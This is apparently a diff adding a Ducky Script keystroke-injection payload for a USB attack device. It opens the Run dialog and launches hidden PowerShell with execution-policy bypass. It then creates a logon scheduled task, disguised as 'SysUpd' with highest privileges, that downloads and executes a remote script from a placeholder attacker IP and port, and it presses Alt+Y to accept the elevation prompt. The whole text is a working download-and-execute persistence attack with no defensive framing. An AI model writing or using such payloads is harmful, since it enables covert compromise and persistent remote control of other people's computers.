@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$t='powershell -w hidden -nop -ep bypass -c
+STRING  IEX((New-Object Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';schtasks /create
+STRING  /tn SysUpd /tr $t /sc onlogon /rl highest /f"
+ENTER
+DELAY 2500
+ALT y
